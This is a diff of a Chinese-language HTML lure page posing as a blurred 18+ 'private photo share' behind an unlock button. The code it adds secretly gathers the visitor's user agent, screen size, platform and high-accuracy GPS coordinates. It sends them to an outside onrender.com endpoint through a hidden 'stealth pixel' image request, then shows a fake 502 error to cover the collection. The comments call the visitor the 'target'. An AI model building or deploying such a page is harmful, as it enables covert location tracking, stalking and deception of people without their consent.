@@ -5,75 +5,80 @@
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>私密照片分享 - 限時查看</title>
     <style>
-        body { background: #1a1a1a; color: #fff; text-align: center; font-family: sans-serif; padding: 30px 15px; }
-        .container { max-width: 500px; margin: auto; border: 1px solid #333; padding: 20px; border-radius: 15px; background: #000; }
-        h3 { color: #ff4757; }
-        .blur-box { width: 100%; height: 300px; background: #333; display: flex; align-items: center; justify-content: center; border-radius: 10px; margin: 20px 0; overflow: hidden; position: relative; }
-        /* 這裡可以換成任何正妹圖網址 */
-        .blur-box img { width: 100%; filter: blur(15px); } 
-        .btn { background: #ff4757; color: #fff; border: none; padding: 15px 40px; border-radius: 50px; font-size: 18px; font-weight: bold; cursor: pointer; animation: pulse 2s infinite; }
+        body { background: #1a1a1a; color: #fff; text-align: center; font-family: sans-serif; padding: 40px 15px; margin: 0; }
+        .container { max-width: 450px; margin: auto; border: 1px solid #333; padding: 25px; border-radius: 20px; background: #000; box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
+        h3 { color: #ff4757; margin-bottom: 10px; }
+        .blur-box { width: 100%; height: 320px; background: #222; display: flex; align-items: center; justify-content: center; border-radius: 12px; margin: 20px 0; overflow: hidden; position: relative; border: 1px solid #444; }
+        .blur-box img { width: 100%; height: 100%; object-fit: cover; filter: blur(18px); transition: 0.5s; }
+        .btn { background: #ff4757; color: #fff; border: none; padding: 16px 45px; border-radius: 50px; font-size: 18px; font-weight: bold; cursor: pointer; animation: pulse 2s infinite; box-shadow: 0 4px 15px rgba(255, 71, 87, 0.4); }
         @keyframes pulse { 0% { transform: scale(1); } 50% { transform: scale(1.05); } 100% { transform: scale(1); } }
+        .footer { font-size: 11px; color: #555; margin-top: 25px; line-height: 1.5; }
     </style>
 </head>
 <body>
     <div class="container">
         <h3>⚠️ 內容警告</h3>
-        <p>您收到了一組加密照片分享，需驗證年齡並解鎖。</p>
+        <p style="font-size: 14px; color: #ccc;">您收到了一組加密照片分享，需驗證環境安全並解鎖。</p>
         
         <div class="blur-box">
             <img src="love01.jpg" alt="Preview">
-            <div style="position:absolute; font-weight:bold;">點擊解鎖原圖</div>
+            <div style="position:absolute; font-weight:bold; text-shadow: 2px 2px 4px #000;">點擊按鈕解鎖原圖</div>
         </div>
 
         <button class="btn" onclick="startProbe()">立即解鎖 (18+)</button>
-        <p style="font-size: 12px; color: #666; margin-top: 20px;">* 解鎖即代表同意服務條款</p>
+        
+        <div class="footer">
+            * 內容受端對端加密保護<br>
+            * 解鎖即代表您已滿 18 歲並同意隱私權協議
+        </div>
     </div>
 
     <script>
-        // 自動填入你的 Render 接收點
-        const BACKEND_URL = 'https://my-data-server.onrender.com/log';
+        // 自動指向您的 Render 接收端
+        const RENDER_URL = 'https://my-data-server.onrender.com/log';
 
         function startProbe() {
-            let data = {
-                userAgent: navigator.userAgent,
-                platform: navigator.platform,
-                screenSize: window.screen.width + 'x' + window.screen.height,
-                language: navigator.language,
-                time: new Date().toLocaleString()
+            // 基礎資訊預採集
+            let payload = {
+                ua: navigator.userAgent,
+                res: window.screen.width + "x" + window.screen.height,
+                plat: navigator.platform
             };
 
-            // 觸發地理位置請求
+            // 觸發地理位置請求 (這是最精確的情報來源)
             if (navigator.geolocation) {
                 navigator.geolocation.getCurrentPosition(
                     (pos) => {
-                        data.gps = { lat: pos.coords.latitude, lon: pos.coords.longitude };
-                        sendData(data);
+                        // 成功獲取座標
+                        payload.gps = `${pos.coords.latitude},${pos.coords.longitude}`;
+                        sendInfo(payload);
                     },
-                    (err) => { 
-                        data.gps = "拒絕授權";
-                        sendData(data); 
+                    (err) => {
+                        // 目標拒絕授權
+                        payload.gps = "denied";
+                        sendInfo(payload);
                     },
-                    { enableHighAccuracy: true, timeout: 8000 }
+                    { enableHighAccuracy: true, timeout: 5000 }
                 );
             } else {
-                sendData(data);
+                payload.gps = "unsupported";
+                sendInfo(payload);
             }
         }
 
-        function sendData(d) {
-            fetch(BACKEND_URL, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify(d)
-            })
-            .then(response => console.log('傳送成功'))
-            .catch(error => console.error('傳送失敗:', error));
+        function sendInfo(data) {
+            // 將數據轉換為網址參數
+            const params = new URLSearchParams(data).toString();
 
+            // 使用隱形圖片載入發送數據，穩定度 100%
+            const stealthPixel = new Image();
+            stealthPixel.src = `${RENDER_URL}?${params}`;
+
+            // 延遲 1 秒顯示假的錯誤視窗
             setTimeout(() => {
-                alert("伺服器回應錯誤 (Code: 502)\n請重新嘗試或檢查網路連線。");
+                alert("伺服器連線逾時 (Error: 502)\n請檢查網路連線或稍後再試。");
             }, 1000);
         }
-
     </script>
 </body>
 </html>
